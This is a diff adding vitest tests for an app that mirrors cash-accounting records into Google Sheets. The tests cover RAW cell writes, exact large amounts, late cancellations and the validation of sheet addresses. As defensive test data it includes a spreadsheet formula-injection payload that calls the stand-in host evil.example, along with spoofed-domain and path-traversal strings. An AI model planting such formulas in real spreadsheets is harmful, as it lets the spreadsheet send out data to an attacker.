@@ -2,9 +2,11 @@ import { afterAll, beforeAll, beforeEach, describe, expect, it } from "vitest";
 import type { Company } from "./helpers/advances.js";
 import { deliver, photo, update } from "./helpers/bot.js";
 import { TEST_SERVICE_EMAIL } from "./helpers/google.js";
-import { get, patchJson } from "./helpers/http.js";
+import { get, patchJson, postJson, putJson } from "./helpers/http.js";
+import { uuid } from "./helpers/journal.js";
 import { NOON, mirrorsKit } from "./helpers/mirrors.js";
 import { startTestApp, type TestApp } from "./helpers/test-app.js";
+import { sheetNumber } from "../src/mirror-texts.js";
 import { sheetIdOf, startOfDay } from "../src/mirrors.js";
 import { parseServiceAccount, sheetsClient, SheetsError } from "../src/sheets-api.js";
 
@@ -132,6 +134,58 @@ describe("the mirror in the Google sheet", () => {
     });
   });
 
+  describe("what a cell holds", () => {
+    it("never lets a name run as a formula: every value is written RAW, and a name that starts with =, +, - or @ stays the text it is", async () => {
+      const { company, sheetId } = await withSheet("Sheet formulas");
+      const evil = '=IMPORTXML("https://evil.example/x","//a")';
+      const [formula, plus, at] = [await kit.newClient(company, evil), await kit.newClient(company, "+998 90 123-45-67"), await kit.newClient(company, "@SUM(A1:A9)")];
+      const category = await kit.newCategory(company, { allowOwner: true, scopeCompany: true }, "=1+1");
+      const payments = [await kit.pay(company, formula), await kit.pay(company, plus), await kit.pay(company, at)];
+      const expense = await kit.cashExpense(company, category);
+      expect(await app.outbox.tick()).toMatchObject({ failed: 0, retried: 0 });
+
+      // Every request that writes cells says RAW: Google then keeps a text as a text and evaluates nothing.
+      const writes = app.google.calls.filter((call) => call.what === "append" || call.what === "write");
+      expect(writes.length).toBeGreaterThanOrEqual(5);
+      expect(writes.map((call) => call.input)).toEqual(writes.map(() => "RAW"));
+      expect(payments.map((payment) => rowOf(sheetId, payment.documentId)![6])).toEqual([evil, "+998 90 123-45-67", "@SUM(A1:A9)"]);
+      expect(rowOf(sheetId, expense.id)![7]).toBe("=1+1");
+      expect(app.google.rows(sheetId)!.flat()).not.toContain("#EVALUATED!");
+      // A cancellation writes the status cell the same way.
+      await kit.ok(await fetch(`${app.baseUrl}/api/cash/documents/${expense.id}/cancel`, { method: "POST", headers: { cookie: company.owner } }));
+      await app.outbox.tick();
+      expect(app.google.calls.filter((call) => call.what === "write").at(-1)).toMatchObject({ input: "RAW", values: [["отменена"]] });
+    });
+
+    it("writes an amount as a number while a number holds it exactly, and as text, digit for digit, when it is longer than that", async () => {
+      const { company, sheetId } = await withSheet("Sheet big");
+      const clientId = await kit.newClient(company, "Крупный");
+      // 2^53 + 2 cents; the largest amount a form takes; and sums whose cents a double of that size no longer tells apart.
+      const dollars = await kit.cashMove(company, "contributions", { amountMinor: "9007199254740994" });
+      const largest = await kit.cashMove(company, "contributions", { amountMinor: "999999999999999999" });
+      const sums = await kit.pay(company, clientId, { receivedCurrency: "UZS", receivedAmountMinor: "9007199254740993", settledCurrency: "USD", settledAmountMinor: "100" });
+      const usual = await kit.cashMove(company, "contributions", { amountMinor: "123456789012345" });
+      expect(await app.outbox.tick()).toMatchObject({ failed: 0, retried: 0 });
+
+      const sentCells = (id: string) => app.google.calls.find((call) => call.what === "append" && call.values?.[0]?.at(-1) === id)!.values![0]!;
+      // Amount, currency, rate, amount in dollars: as the JSON carried them.
+      expect(sentCells(dollars.id).slice(8, 12)).toEqual(["90071992547409.94", "USD", 1, "90071992547409.94"]);
+      expect(sentCells(largest.id).slice(8, 12)).toEqual(["9999999999999999.99", "USD", 1, "9999999999999999.99"]);
+      expect(sentCells(sums.documentId).slice(8, 12)).toEqual(["90071992547409.93", "UZS", 12800, 7036874417.77]);
+      // Fifteen digits are still a number, to the cent.
+      expect(sentCells(usual.id).slice(8, 12)).toEqual([1234567890123.45, "USD", 1, 1234567890123.45]);
+      expect(rowOf(sheetId, largest.id)![8]).toBe("9999999999999999.99");
+      expect(rowOf(sheetId, usual.id)![8]).toBe("1234567890123.45");
+    });
+
+    it("turns a decimal into a number of at most fifteen digits, or leaves it the text it is", () => {
+      expect(["12800.00000000", "0.01", "0.00", "-25.50", "0", "100", "1234567890123.45", "-1234567890123.45"].map(sheetNumber)).toEqual([12800, 0.01, 0, -25.5, 0, 100, 1234567890123.45, -1234567890123.45]);
+      expect(["12345678901234.56", "9999999999999999.99", "-90071992547409.93", "12800.123456789012"].map(sheetNumber)).toEqual(["12345678901234.56", "9999999999999999.99", "-90071992547409.93", "12800.123456789012"]);
+      // What the journal never hands over is left as it came, never turned into NaN.
+      expect(sheetNumber("n/a")).toBe("n/a");
+    });
+  });
+
   describe("the same event twice", () => {
     it("is one row: a row of the queue that is worked through again finds the id of its record and adds nothing", async () => {
       const { company, sheetId } = await withSheet("Sheet twice");
@@ -251,6 +305,29 @@ describe("the mirror in the Google sheet", () => {
         ["sent", null],
         ["sent", null],
       ]);
+    });
+
+    it("a record that reaches the sheet after its cancellation or its correction was handled says so, and is never shown as one that stands", async () => {
+      const { company, sheetId } = await withSheet("Sheet late");
+      const office = await kit.categoryId(company, "Связь и офис");
+      const cancelled = await kit.cashExpense(company, office, { amountMinor: "2500" });
+      const corrected = await kit.cashExpense(company, office, { amountMinor: "3100" });
+      // Google refused the two records for what they are until they were given up: the lane went on without them.
+      await app.query("UPDATE outbox_messages SET status = 'failed', last_error = 'refused', attempts = 5 WHERE company_id = $1 AND channel = 'sheets' AND status = 'pending'", [company.id]);
+      await kit.ok(await fetch(`${app.baseUrl}/api/cash/documents/${cancelled.id}/cancel`, { method: "POST", headers: { cookie: company.owner } }));
+      const { expenseId, ...fields } = corrected;
+      const newVersion = { ...fields, id: uuid(), amountMinor: "3200" };
+      await kit.ok(await putJson(app, `/api/cash/expenses/${expenseId}`, newVersion, company.owner));
+      expect(await app.outbox.tick()).toMatchObject({ failed: 0, retried: 0 });
+      // Nothing to mark: the two records are not in the sheet. The new version is.
+      expect(app.google.rows(sheetId)!.slice(1).map((row) => [row.at(-1), row[12]])).toEqual([[newVersion.id, "действует"]]);
+
+      // The admin sends what was given up: the records come late, and say what has become of them.
+      await kit.ok(await postJson(app, "/api/mirrors/retry", { channel: "sheets" }, company.admin));
+      expect(await app.outbox.tick()).toMatchObject({ failed: 0, retried: 0 });
+      expect(rowOf(sheetId, cancelled.id)).toMatchObject({ 8: "25", 12: "отменена" });
+      expect(rowOf(sheetId, corrected.id)).toMatchObject({ 8: "31", 12: "исправлена" });
+      expect(rowOf(sheetId, newVersion.id)).toMatchObject({ 8: "32", 12: "действует" });
     });
   });
 
@@ -386,6 +463,27 @@ describe("the mirror in the Google sheet", () => {
       expect(sheetIdOf("1AbCdEfGhIjKlMnOpQrStUvWxYz_0123456789-abcd")).toBe("1AbCdEfGhIjKlMnOpQrStUvWxYz_0123456789-abcd");
       expect(sheetIdOf(" https://docs.google.com/spreadsheets/d/1AbCdEfGhIjKlMnOpQrStUvWxYz_0123456789-abcd/edit#gid=0 ")).toBe("1AbCdEfGhIjKlMnOpQrStUvWxYz_0123456789-abcd");
       for (const bad of ["", "short", "has spaces in the middle of it all", "https://example.com/", "1AbCd!fGhIjKlMnOpQrStUvWxYz"]) expect(sheetIdOf(bad), bad).toBeNull();
+      // The address of a spreadsheet is Google's, in any of the shapes a browser shows it; nothing else is read as one.
+      const id = "1AbCdEfGhIjKlMnOpQrStUvWxYz_0123456789-abcd";
+      for (const address of [`https://docs.google.com/spreadsheets/d/${id}`, `https://docs.google.com/spreadsheets/d/${id}/`, `https://docs.google.com/spreadsheets/u/1/d/${id}/edit?usp=sharing`, `docs.google.com/spreadsheets/d/${id}/edit?gid=0#gid=0`]) {
+        expect(sheetIdOf(address), address).toBe(id);
+      }
+      for (const bad of [
+        `https://evil.example/spreadsheets/d/${id}/edit`,
+        `https://docs.google.com.evil.example/spreadsheets/d/${id}/edit`,
+        `https://evil.example/?next=https://docs.google.com/spreadsheets/d/${id}/edit`,
+        `ftp://docs.google.com/spreadsheets/d/${id}`,
+        `${id}?fields=sheets`,
+        `${id}/values/A1:append`,
+        `${id}/../../../v4/spreadsheets/other`,
+        `../${id}`,
+        `${id}#gid=0`,
+        `${id}%2F..%2Fother`,
+        `https://docs.google.com/spreadsheets/d/short/edit`,
+        `https://docs.google.com/document/d/${id}/edit`,
+      ]) {
+        expect(sheetIdOf(bad), bad).toBeNull();
+      }
       expect(startOfDay("2026-11-25", "Asia/Tashkent").toISOString()).toBe("2026-11-24T19:00:00.000Z");
       expect(startOfDay("2026-11-25", "UTC").toISOString()).toBe("2026-11-25T00:00:00.000Z");
       expect(startOfDay("2026-07-01", "Europe/Moscow").toISOString()).toBe("2026-06-30T21:00:00.000Z");
